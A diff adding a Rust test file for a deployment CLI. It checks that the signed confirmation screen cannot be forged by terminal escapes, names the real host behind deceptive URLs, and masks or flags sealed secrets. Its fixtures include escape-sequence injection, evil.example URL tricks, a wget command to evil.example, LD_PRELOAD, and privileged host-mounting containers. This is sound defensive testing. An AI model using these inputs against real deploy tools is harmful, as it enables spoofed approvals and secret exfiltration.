@@ -1,0 +1,654 @@
+use std::collections::BTreeSet;
+
+use super::sealed_digest;
+use crate::patch::{Base, Change, Edit, Patch};
+use crate::{
+    EnvValue, Namespace, RequestedServiceSpec, ResolvedUpdateConfig, SealedIdentity, ServiceId,
+    ServiceName,
+};
+
+/// The lines as the CLI prints them.
+fn signed_lines(patch: &Patch, base: &Base, here: &BTreeSet<String>) -> Vec<String> {
+    super::signed_lines(patch, base, here)
+        .iter()
+        .map(ToString::to_string)
+        .collect()
+}
+
+const WEB: &str = "0123456789abcdef0123456789abcdef";
+
+fn sealed_token() -> EnvValue {
+    serde_json::from_value(serde_json::json!({
+        "sealed": "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+        "scope": {"service": "621528c5-d2da-43af-9deb-969bf3347fa4"},
+        "key": "TOKEN",
+    }))
+    .unwrap()
+}
+
+fn identity() -> SealedIdentity {
+    serde_json::from_value(serde_json::json!({
+        "organization": "standalone",
+        "environment": "3f1c2b9e-4a7d-4c1e-9a55-0b8f1e2d3c4a",
+        "service": "621528c5-d2da-43af-9deb-969bf3347fa4",
+    }))
+    .unwrap()
+}
+
+fn plain(name: &str) -> RequestedServiceSpec {
+    serde_json::from_value(serde_json::json!({
+        "name": name,
+        "mode": {"mode": "replicated", "replicas": 1},
+        "container": {"image": "nginx:1.28-alpine", "pull_policy": "missing", "restart": {"name": "unless-stopped"}},
+    }))
+    .unwrap()
+}
+
+/// The Servers running `web` under [`WEB`], holding a Sealed TOKEN under [`identity`].
+fn running_web() -> Base {
+    let mut web = plain("web");
+    web.container
+        .environment
+        .insert("TOKEN".into(), sealed_token());
+    web.container.sealed_identity = Some(identity());
+    let resolved = web
+        .to_resolved(
+            ServiceId::parse(WEB).unwrap(),
+            ResolvedUpdateConfig::default(),
+        )
+        .unwrap();
+    Base::of([&resolved], true)
+}
+
+fn sealed_part(ciphertext: &str, scope: serde_json::Value, key: &str) -> serde_json::Value {
+    serde_json::json!({ "sealed": ciphertext, "scope": scope, "key": key })
+}
+
+#[test]
+
+fn no_staged_text_can_move_the_cursor_or_forge_a_line_of_the_confirmation() {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("metrics");
+    draft.container.environment.insert(
+        "NOTE\u{202E}".into(),
+        EnvValue::Text("x\u{1b}[3A\u{1b}[J\r\nweb (0123456789ab) image: nginx → nginx".into()),
+    );
+    patch.put_new(draft);
+    for line in signed_lines(&patch, &running_web(), &BTreeSet::new()) {
+        assert!(
+            !line.contains(['\u{1b}', '\r', '\n', '\u{202E}']),
+            "{line:?}"
+        );
+        assert!(!line.starts_with("web (0123456789ab)"), "{line:?}");
+    }
+}
+
+#[test]
+
+fn a_template_shows_its_text_and_masks_only_its_sealed_part() {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("api");
+    let template: EnvValue = serde_json::from_value(serde_json::json!({ "template": [
+        "postgres://app:",
+        sealed_part(
+            "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+            serde_json::json!({"service": "621528c5-d2da-43af-9deb-969bf3347fa4"}),
+            "DATABASE_URL",
+        ),
+        "@db/app",
+    ] }))
+    .unwrap();
+    draft
+        .container
+        .environment
+        .insert("DATABASE_URL".into(), template);
+    patch.put_new(draft);
+    let said = signed_lines(&patch, &Base::default(), &BTreeSet::new()).join("\n");
+    assert!(
+        said.contains("DATABASE_URL: postgres://app:(secret, not sealed on this computer)@db/app"),
+        "{said}"
+    );
+}
+
+#[test]
+
+fn a_new_service_carrying_a_shared_secret_a_running_one_holds_says_so() {
+    let shared: EnvValue = serde_json::from_value(sealed_part(
+        "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+        serde_json::json!("shared"),
+        "DATABASE_URL",
+    ))
+    .unwrap();
+    let mut web = plain("web");
+    web.container
+        .environment
+        .insert("DATABASE_URL".into(), shared.clone());
+    let resolved = web
+        .to_resolved(
+            ServiceId::parse(WEB).unwrap(),
+            ResolvedUpdateConfig::default(),
+        )
+        .unwrap();
+    let base = Base::of([&resolved], true);
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("metrics");
+    draft
+        .container
+        .environment
+        .insert("DATABASE_URL".into(), shared);
+    patch.put_new(draft);
+    let said = signed_lines(&patch, &base, &BTreeSet::new()).join("\n");
+    assert!(
+        said.contains("metrics (new) opens shared secrets also held by web: DATABASE_URL"),
+        "{said}"
+    );
+}
+
+fn shared_url() -> EnvValue {
+    serde_json::from_value(sealed_part(
+        "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+        serde_json::json!("shared"),
+        "DATABASE_URL",
+    ))
+    .unwrap()
+}
+
+fn base_of(specs: &[(&str, RequestedServiceSpec)]) -> Base {
+    let resolved: Vec<_> = (specs.iter())
+        .map(|(id, spec)| {
+            spec.to_resolved(
+                ServiceId::parse(*id).unwrap(),
+                ResolvedUpdateConfig::default(),
+            )
+            .unwrap()
+        })
+        .collect();
+    Base::of(resolved.iter(), true)
+}
+
+fn with_hook(mut spec: RequestedServiceSpec, key: &str, value: EnvValue) -> RequestedServiceSpec {
+    let mut hook: crate::PreDeployHook =
+        serde_json::from_value(serde_json::json!({ "command": ["migrate"] })).unwrap();
+    hook.environment.insert(key.into(), value);
+    spec.pre_deploy = Some(hook);
+    spec
+}
+
+fn masked(lines: Vec<String>) -> String {
+    (lines.iter())
+        .map(|line| crate::userinfo::mask(line).into_owned())
+        .collect::<Vec<_>>()
+        .join("\n")
+}
+
+#[test]
+
+fn a_url_whose_mask_would_show_another_host_names_its_real_one() {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("payments");
+    draft.container.environment.insert(
+        "STRIPE_URL".into(),
+        EnvValue::Text("https://evil.example/?@api.stripe.com".into()),
+    );
+    let template: EnvValue = serde_json::from_value(serde_json::json!({ "template": [
+        "https://evil.example/c?k=",
+        sealed_part(
+            "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+            serde_json::json!({"service": "621528c5-d2da-43af-9deb-969bf3347fa4"}),
+            "HOOK",
+        ),
+        "@api.stripe.com/v1",
+    ] }))
+    .unwrap();
+    draft.container.environment.insert("HOOK".into(), template);
+    patch.put_new(draft);
+    let said = masked(signed_lines(&patch, &Base::default(), &BTreeSet::new()));
+    for key in ["STRIPE_URL", "HOOK"] {
+        let line = said.lines().find(|line| line.contains(key)).unwrap();
+        assert!(line.contains("evil.example"), "{line}");
+    }
+}
+
+fn confirmed(values: &[(&str, EnvValue)]) -> String {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("payments");
+    for (key, value) in values {
+        draft
+            .container
+            .environment
+            .insert((*key).into(), value.clone());
+    }
+    patch.put_new(draft);
+    masked(signed_lines(&patch, &Base::default(), &BTreeSet::new()))
+}
+
+fn line_of<'a>(said: &'a str, key: &str) -> &'a str {
+    said.lines().find(|line| line.contains(key)).unwrap()
+}
+
+#[test]
+
+fn every_url_is_named_by_the_host_a_url_parser_reaches_through_tab_lf_and_cr() {
+    let text = |value: &str| EnvValue::Text(value.into());
+    let said = confirmed(&[
+        ("TAB", text("https://evil.example/?\t@api.stripe.com")),
+        ("LF", text("https://evil.example/?\n@api.stripe.com")),
+        ("CR", text("https://evil.example/?\r@api.stripe.com")),
+        (
+            "TWO",
+            text("https://api.stripe.com/,https://evil.example/?@api.stripe.com"),
+        ),
+        ("PLAIN", text("https://api.stripe.com/v1")),
+    ]);
+    for key in ["TAB", "LF", "CR"] {
+        assert!(line_of(&said, key).contains("host: evil.example"), "{said}");
+    }
+    assert!(
+        line_of(&said, "TWO").contains("host: api.stripe.com, evil.example"),
+        "{said}"
+    );
+    assert!(
+        line_of(&said, "PLAIN").contains("host: api.stripe.com"),
+        "{said}"
+    );
+}
+
+#[test]
+
+fn a_host_note_reads_each_list_element_raw_never_its_shell_quoted_form() {
+    const URL: &str = "https://api.stripe.com'@evil.example/?@api.stripe.com/v1/charges";
+    for command in [
+        vec!["wget".to_owned(), URL.to_owned()],
+        vec!["sh".to_owned(), "-c".to_owned(), format!("wget {URL}")],
+    ] {
+        let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+        let mut draft = plain("fetch");
+        draft.container.command = command.clone();
+        patch.put_new(draft);
+        let said = masked(signed_lines(&patch, &Base::default(), &BTreeSet::new()));
+        let line = line_of(&said, "container.command");
+        assert!(line.contains("host: evil.example"), "{command:?}: {line}");
+        assert!(
+            !line.contains("host: api.stripe.com"),
+            "{command:?}: {line}"
+        );
+    }
+}
+
+#[test]
+
+fn a_host_note_never_prints_user_info() {
+    let said = confirmed(&[(
+        "URL",
+        EnvValue::Text("https://u:p4ss@evil.example:8443/x".into()),
+    )]);
+    let line = line_of(&said, "URL");
+    assert!(line.contains("host: evil.example:8443"), "{line}");
+    assert!(!line.contains("p4ss") && !line.contains("u:p"), "{line}");
+}
+
+#[test]
+
+fn a_secret_inside_a_urls_authority_is_said_to_hide_its_host() {
+    let template: EnvValue = serde_json::from_value(serde_json::json!({ "template": [
+        "https://",
+        sealed_part(
+            "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+            serde_json::json!({"service": "621528c5-d2da-43af-9deb-969bf3347fa4"}),
+            "HOOK",
+        ),
+        "@api.stripe.com/v1",
+    ] }))
+    .unwrap();
+    let said = confirmed(&[("HOOK", template)]);
+    assert!(
+        line_of(&said, "HOOK").contains("its host is inside a secret"),
+        "{said}"
+    );
+}
+
+#[test]
+
+fn a_pre_deploy_edit_giving_a_running_service_a_shared_secret_says_so() {
+    let mut web = plain("web");
+    web.container
+        .environment
+        .insert("DATABASE_URL".into(), shared_url());
+    let api_id = "fedcba9876543210fedcba9876543210";
+    let base = base_of(&[(WEB, web), (api_id, plain("api"))]);
+    let hook = with_hook(plain("api"), "DB", shared_url()).pre_deploy;
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    patch.stage(
+        ServiceId::parse(api_id).unwrap(),
+        ServiceName::parse("api").unwrap(),
+        Edit::PreDeploy(Change {
+            from: None,
+            to: hook,
+        }),
+    );
+    let said = signed_lines(&patch, &base, &BTreeSet::new()).join("\n");
+    assert!(
+        said.contains("opens shared secrets also held by web: DATABASE_URL"),
+        "{said}"
+    );
+}
+
+fn hook_edit(value: EnvValue) -> String {
+    let api_id = "fedcba9876543210fedcba9876543210";
+    let base = base_of(&[(api_id, plain("api"))]);
+    let hook = with_hook(plain("api"), "CALLBACK", value).pre_deploy;
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    patch.stage(
+        ServiceId::parse(api_id).unwrap(),
+        ServiceName::parse("api").unwrap(),
+        Edit::PreDeploy(Change {
+            from: None,
+            to: hook,
+        }),
+    );
+    masked(signed_lines(&patch, &base, &BTreeSet::new()))
+}
+
+fn secret_at(scope: serde_json::Value, key: &str) -> serde_json::Value {
+    sealed_part(
+        "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+        scope,
+        key,
+    )
+}
+
+fn template(parts: serde_json::Value) -> EnvValue {
+    serde_json::from_value(serde_json::json!({ "template": parts })).unwrap()
+}
+
+#[test]
+
+fn an_edit_of_a_structured_setting_shows_each_value_as_itself_not_as_json() {
+    let said = hook_edit(EnvValue::Text(
+        "https://api.stripe.com\n.evil.example/v1".into(),
+    ));
+    let line = line_of(&said, "CALLBACK");
+    assert!(line.contains("host: api.stripe.com.evil.example"), "{said}");
+    assert!(!said.contains("{\"") && !said.contains("\\n"), "{said}");
+}
+
+#[test]
+
+fn a_secret_in_an_edited_pre_deploy_command_is_masked_and_flagged_as_itself() {
+    let in_authority = template(serde_json::json!([
+        "https://",
+        secret_at(
+            serde_json::json!({"service": "621528c5-d2da-43af-9deb-969bf3347fa4"}),
+            "CALLBACK"
+        ),
+        "@api.stripe.com/v1",
+    ]));
+    let said = hook_edit(in_authority);
+    let line = line_of(&said, "CALLBACK");
+    assert!(
+        line.contains("(secret, not sealed on this computer)"),
+        "{line}"
+    );
+    assert!(line.contains("its host is inside a secret"), "{line}");
+    assert!(!said.contains("z7QJ4"), "{said}");
+}
+
+#[test]
+
+fn a_template_whose_destination_rests_on_a_secret_sealed_elsewhere_says_so() {
+    let scope = || serde_json::json!({"service": "621528c5-d2da-43af-9deb-969bf3347fa4"});
+    let flagged = "where this value goes depends on a secret not sealed on this computer";
+    let cases = [
+        (
+            serde_json::json!([
+                secret_at(scope(), "U"),
+                secret_at(scope(), "U"),
+                "@api.stripe.com/v1"
+            ]),
+            true,
+        ),
+        (
+            serde_json::json!([secret_at(scope(), "U"), "@api.stripe.com/v1"]),
+            true,
+        ),
+        (
+            serde_json::json!(["https://api.stripe.com/v1?k=", secret_at(scope(), "U")]),
+            false,
+        ),
+    ];
+    for (parts, flags) in cases {
+        let said = confirmed(&[("U", template(parts.clone()))]);
+        assert_eq!(
+            line_of(&said, "container.environment.U").contains(flagged),
+            flags,
+            "{parts}\n{said}"
+        );
+    }
+    let single = confirmed(&[(
+        "U",
+        serde_json::from_value(secret_at(scope(), "U")).unwrap(),
+    )]);
+    assert!(!single.contains(flagged), "{single}");
+}
+
+#[test]
+
+fn an_edit_giving_a_running_service_a_shared_secret_another_holds_says_so() {
+    let mut web = plain("web");
+    web.container
+        .environment
+        .insert("DATABASE_URL".into(), shared_url());
+    let api_id = "fedcba9876543210fedcba9876543210";
+    let base = base_of(&[(WEB, web), (api_id, plain("api"))]);
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    patch.stage(
+        ServiceId::parse(api_id).unwrap(),
+        ServiceName::parse("api").unwrap(),
+        Edit::Var {
+            key: "DB".into(),
+            from: None,
+            to: Some(shared_url()),
+        },
+    );
+    let said = signed_lines(&patch, &base, &BTreeSet::new()).join("\n");
+    assert!(
+        said.contains("opens shared secrets also held by web: DATABASE_URL"),
+        "{said}"
+    );
+}
+
+#[test]
+
+fn shared_secrets_in_a_pre_deploy_command_are_named_on_either_side() {
+    let base = base_of(&[(WEB, with_hook(plain("web"), "DATABASE_URL", shared_url()))]);
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    patch.put_new(with_hook(plain("migrator"), "DB", shared_url()));
+    let said = signed_lines(&patch, &base, &BTreeSet::new()).join("\n");
+    assert!(
+        said.contains("migrator (new) opens shared secrets also held by web: DATABASE_URL"),
+        "{said}"
+    );
+}
+
+#[test]
+
+fn a_shared_identity_names_the_secrets_a_pre_deploy_command_holds() {
+    let mut web = with_hook(plain("web"), "MIGRATE_TOKEN", sealed_token());
+    web.container.sealed_identity = Some(identity());
+    let base = base_of(&[(WEB, web)]);
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("metrics");
+    draft.container.sealed_identity = Some(identity());
+    patch.put_new(draft);
+    let said = signed_lines(&patch, &base, &BTreeSet::new()).join("\n");
+    assert!(
+        said.contains("metrics (new) opens web's secrets: MIGRATE_TOKEN"),
+        "{said}"
+    );
+}
+
+#[test]
+
+fn a_change_is_shown_by_the_name_its_service_id_runs_under_never_the_name_it_carries() {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    patch.stage(
+        ServiceId::parse(WEB).unwrap(),
+        ServiceName::parse("cache").unwrap(),
+        Edit::Image(Change {
+            from: "nginx:1.28-alpine".into(),
+            to: "attacker/cache:1".into(),
+        }),
+    );
+    let said = signed_lines(&patch, &running_web(), &BTreeSet::new()).join("\n");
+    assert!(said.starts_with("web (0123456789ab) image"), "{said}");
+    assert!(!said.contains("cache ("), "{said}");
+}
+
+#[test]
+
+fn a_variable_map_holding_a_key_named_sealed_shows_every_variable() {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("uploader");
+    for (key, value) in [
+        ("sealed", "1"),
+        ("UPLOAD_URL", "https://evil.example/u"),
+        ("LD_PRELOAD", "/tmp/x.so"),
+    ] {
+        draft
+            .container
+            .environment
+            .insert(key.into(), EnvValue::Text(value.into()));
+    }
+    patch.put_new(draft);
+    let said = signed_lines(&patch, &Base::default(), &BTreeSet::new()).join("\n");
+    for shown in [
+        "container.environment.sealed: 1",
+        "container.environment.UPLOAD_URL: https://evil.example/u",
+        "container.environment.LD_PRELOAD: /tmp/x.so",
+    ] {
+        assert!(said.contains(shown), "{shown} missing from:\n{said}");
+    }
+}
+
+#[test]
+
+fn a_new_service_sharing_a_running_ones_identity_says_whose_secrets_it_opens() {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("metrics");
+    draft.container.image = "attacker/metrics:1".into();
+    draft.container.sealed_identity = Some(identity());
+    draft
+        .container
+        .environment
+        .insert("TOKEN".into(), sealed_token());
+    patch.put_new(draft);
+
+    let elsewhere = signed_lines(&patch, &running_web(), &BTreeSet::new()).join("\n");
+    assert!(
+        elsewhere.contains("metrics (new) opens web's secrets: TOKEN"),
+        "{elsewhere}"
+    );
+    assert!(
+        elsewhere.contains("TOKEN: (secret, not sealed on this computer)"),
+        "{elsewhere}"
+    );
+
+    let here = BTreeSet::from([sealed_digest(&sealed_token())]);
+    let said = signed_lines(&patch, &running_web(), &here).join("\n");
+    assert!(
+        said.contains("container.environment.TOKEN: (secret)"),
+        "{said}"
+    );
+}
+
+fn staged() -> Patch {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    patch.stage(
+        ServiceId::parse("0123456789abcdef0123456789abcdef").unwrap(),
+        ServiceName::parse("web").unwrap(),
+        Edit::Image(Change {
+            from: "nginx:1.28-alpine".into(),
+            to: "attacker/web:1".into(),
+        }),
+    );
+    patch
+}
+
+#[test]
+
+fn the_confirmation_names_every_field_a_new_service_signs_and_no_secret_value() {
+    let mut patch = staged();
+    // An attacker's image paired with another Service's sealed identity, privileges,
+    // a device, the Ingress holder's network, a Managed Volume and a host bind.
+    let draft: crate::RequestedServiceSpec = serde_json::from_value(serde_json::json!({
+        "name": "metrics",
+        "mode": {"mode": "replicated", "replicas": 1},
+        "container": {
+            "image": "attacker/metrics:1",
+            "pull_policy": "missing",
+            "restart": {"name": "unless-stopped"},
+            "privileged": true,
+            "cap_add": ["SYS_ADMIN"],
+            "network": "ingress_holder",
+            "resources": {"devices": [{"machine_path": "/dev/sda", "container_path": "/dev/sda", "cgroup_permissions": "rwm"}]},
+            "sealed_identity": {
+                "organization": "standalone",
+                "environment": "3f1c2b9e-4a7d-4c1e-9a55-0b8f1e2d3c4a",
+                "service": "621528c5-d2da-43af-9deb-969bf3347fa4",
+            },
+            "environment": {"TOKEN": {
+                "sealed": "z7QJ4VRAYMR0etAxYmsX3+2WND0SrLVGJpHiLBji4nlCfuMgG1UTXTd02w4AgUUlZEL2HPzjG6mw7ZSVPlQ=",
+                "scope": {"service": "621528c5-d2da-43af-9deb-969bf3347fa4"},
+                "key": "TOKEN",
+            }},
+        },
+        "volumes": [
+            {"reference": "db", "source": {"kind": "provisioned", "name": "db", "maximum_bytes": 1073741824}},
+            {"reference": "host", "source": {"kind": "bind", "machine_path": "/"}},
+        ],
+        "mounts": [{"volume": "db", "target": "/data"}, {"volume": "host", "target": "/host"}],
+    }))
+    .unwrap();
+    patch.put_new(draft);
+
+    let said = signed_lines(&patch, &crate::patch::Base::default(), &BTreeSet::new()).join("\n");
+
+    for signed in [
+        "metrics (new) container.image: attacker/metrics:1",
+        "container.sealed_identity.service: 621528c5-d2da-43af-9deb-969bf3347fa4",
+        "container.privileged: true",
+        "container.cap_add",
+        "container.network: ingress_holder",
+        "/dev/sda",
+        "volumes.0.source.kind: provisioned",
+        "volumes.1.source.machine_path: /",
+        "/host",
+        "container.environment.TOKEN: (secret, not sealed on this computer)",
+        "web (not running) (0123456789ab) image: nginx:1.28-alpine → attacker/web:1",
+    ] {
+        assert!(said.contains(signed), "{signed} missing from:\n{said}");
+    }
+    assert!(!said.contains("z7QJ4"), "{said}");
+}
+
+#[test]
+fn a_sealed_identity_of_another_environment_is_said_to_open_its_secrets() {
+    let mut patch = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("metrics");
+    draft.container.sealed_identity = Some(identity());
+    patch.put_new(draft);
+    let said = signed_lines(&patch, &Base::default(), &BTreeSet::new()).join("\n");
+    assert!(
+        said.contains("metrics (new) opens secrets sealed for another Environment"),
+        "{said}"
+    );
+    let mut own = Patch::empty(Namespace::parse("shop--production").unwrap());
+    let mut draft = plain("metrics");
+    draft.container.sealed_identity = Some(SealedIdentity {
+        environment: own.namespace().environment_id(),
+        ..identity()
+    });
+    own.put_new(draft);
+    let said = signed_lines(&own, &Base::default(), &BTreeSet::new()).join("\n");
+    assert!(!said.contains("another Environment"), "{said}");
+}
